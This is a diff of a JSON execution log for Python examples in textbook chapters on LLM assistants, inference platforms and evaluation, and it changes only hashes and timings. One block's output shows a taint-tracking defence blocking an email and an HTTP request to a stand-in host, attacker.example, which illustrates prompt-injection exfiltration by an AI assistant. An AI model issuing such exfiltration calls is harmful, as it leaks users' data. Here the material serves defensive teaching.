@@ -1593,7 +1593,7 @@
   "file": "chapters/88-llm-products-rag-assistants.md",
   "python_fences": 11,
   "interpreter": "/home/agjaci-iit.local/miniconda3/envs/ss/bin/python",
-  "python_code_sha256": "d8d19bfd8f34dc68d5e7d275c9213e13938ccc9fa897a48fbafb52e011652e0a",
+  "python_code_sha256": "7d8d6610ebf5174d7b51e3c77a8a56e01444d48860279988855306a9ebeba039",
   "execution": {
    "status": "pass",
    "seconds": 3.6,
@@ -1613,7 +1613,7 @@
     {
      "block": 3,
      "status": "pass",
-     "seconds": 1.1,
+     "seconds": 1.11,
      "stdout": "send_email(to=alice@corp.example, body=Q3 revenue summary ...): allowed\nsend_email(to=eve@attacker.example, body=Q3 revenue summary ...): blocked: tainted to\nhttp_get(url=https://attacker.example): blocked: tainted url\nspread of attack difficulty 0.0: per-detector miss 0.200, all three miss 0.0082 (independent product 0.0080)\nspread of attack difficulty 1.5: per-detector miss 0.200, all three miss 0.0401 (independent product 0.0080)\nspread of attack difficulty 3.0: per-detector miss 0.200, all three miss 0.0868 (independent product 0.0080)\n"
     },
     {
@@ -1631,7 +1631,7 @@
     {
      "block": 6,
      "status": "pass",
-     "seconds": 1.76,
+     "seconds": 1.73,
      "stdout": "true win rate 0.58; raw judge rate 0.609 +/- 0.021; expected raw rate 0.598; corrected 0.596, bootstrap 95% interval [0.499, 0.681]\ncoverage of the true win rate over 300 studies: raw interval 0.610, corrected bootstrap 0.940\n"
     },
     {
@@ -1674,7 +1674,7 @@
   "file": "chapters/89-large-model-inference-platforms.md",
   "python_fences": 13,
   "interpreter": "/home/agjaci-iit.local/miniconda3/envs/ss/bin/python",
-  "python_code_sha256": "437095e76190dc32c910dfd9de005f870a9beb42999962eb8a563a563a09a25a",
+  "python_code_sha256": "4ff3f11406b8bfee4a51decf0bc662cdecf78c1eca21c2307311aecd1d2be6a5",
   "execution": {
    "status": "pass",
    "seconds": 5.8,
@@ -1694,7 +1694,7 @@
     {
      "block": 3,
      "status": "pass",
-     "seconds": 2.82,
+     "seconds": 2.85,
      "stdout": "B= 10: worst case   20480, pooled 0.999 quantile    11925, normal approximation    11144 output tokens\nB= 60: worst case  122880, pooled 0.999 quantile    49076, normal approximation    48269 output tokens\nB=200: worst case  409600, pooled 0.999 quantile   142273, normal approximation   141555 output tokens\narrival rate 10.0 requests/s\n  reserve maximum (2,048)      3710 output tok/s,  1830 done,    0.0 preemptions/1000, recompute share 0.000, p99 wait 109.82 s, backlog 1111\n  reserve 600 tokens           5162 output tok/s,  2529 done,    0.0 preemptions/1000, recompute share 0.000, p99 wait 31.96 s, backlog 313\n  reserve 0, no watermark      4264 output tok/s,  2068 done,  525.6 preemptions/1000, recompute share 0.330, p99 wait 68.79 s, backlog 706\n  reserve 0, 10% watermark     5316 output tok/s,  2605 done,    0.0 preemptions/1000, recompute share 0.000, p99 wait 21.81 s, backlog 219\narrival rate 8.0 requests/s\n  reserve maximum (2,048)      3664 output tok/s,  1878 done,    0.0 preemptions/1000, recompute share 0.000, p99 wait 53.77 s, backlog 402\n  reserve 600 tokens           4385 output tok/s,  2231 done,    0.0 preemptions/1000, recompute share 0.000, p99 wait  0.58 s, backlog 0\n  reserve 0, no watermark      4385 output tok/s,  2231 done,    0.0 preemptions/1000, recompute share 0.000, p99 wait  0.28 s, backlog 0\n  reserve 0, 10% watermark     4385 output tok/s,  2231 done,    0.0 preemptions/1000, recompute share 0.000, p99 wait  0.28 s, backlog 0\n"
     },
     {
@@ -1748,7 +1748,7 @@
     {
      "block": 12,
      "status": "pass",
-     "seconds": 0.49,
+     "seconds": 0.5,
      "stdout": "one worker holds up to 320 requests/s\nrate   50, workers 1, wait up to  0 ms: mean  150 ms, p99  199 ms, batch  5.0\nrate   50, workers 1, wait up to 50 ms: mean  150 ms, p99  199 ms, batch  5.1\nrate  250, workers 1, wait up to  0 ms: mean  151 ms, p99  202 ms, batch 25.1\nrate  250, workers 1, wait up to 50 ms: mean  151 ms, p99  200 ms, batch 25.1\nrate  310, workers 1, wait up to  0 ms: mean  192 ms, p99  373 ms, batch 30.9\nrate  310, workers 1, wait up to 50 ms: mean  192 ms, p99  462 ms, batch 31.0\nrate 2000, workers 9, wait up to  0 ms: mean  142 ms, p99  189 ms, batch 22.2\nrate 2000, workers 9, wait up to 50 ms: mean  108 ms, p99  119 ms, batch 32.0\ncapacity 24.4 requests/s\n12 requests/s: busy 0.492, mean wait    20 ms (formula    20), p99   134 ms\n20 requests/s: busy 0.820, mean wait    94 ms (formula    93), p99   484 ms\n22 requests/s: busy 0.902, mean wait   188 ms (formula   189), p99   896 ms\n23 requests/s: busy 0.943, mean wait   354 ms (formula   339), p99  1772 ms\n24 requests/s: busy 0.984, mean wait  1264 ms (formula  1261), p99  4848 ms\nbreak-even 31.2 s; cost relative to a planner who knows the duration:\n  drop at once           3.29\n  hold 15 s              1.41\n  hold until break-even  1.51\n  hold always            2.94\n"
     },
     {
@@ -2166,10 +2166,10 @@
   "file": "chapters/95-evaluation-systems.md",
   "python_fences": 11,
   "interpreter": "/home/agjaci-iit.local/miniconda3/envs/ss/bin/python",
-  "python_code_sha256": "388418e3fc8a2b7a94db4ea2e311db6dc4dea348a0ac4f6b676c9decd1e2260e",
+  "python_code_sha256": "07d6506faa26cace69ff448bc22df4e2dda98b15222cbc5e177f3887dff37782",
   "execution": {
    "status": "pass",
-   "seconds": 8.0,
+   "seconds": 7.9,
    "blocks": [
     {
      "block": 1,
@@ -2216,7 +2216,7 @@
     {
      "block": 8,
      "status": "pass",
-     "seconds": 5.75,
+     "seconds": 5.72,
      "stdout": "mean false findings without correction: 2.54; global-null share of releases with any false finding: Holm 0.07, BH 0.07\n"
     },
     {
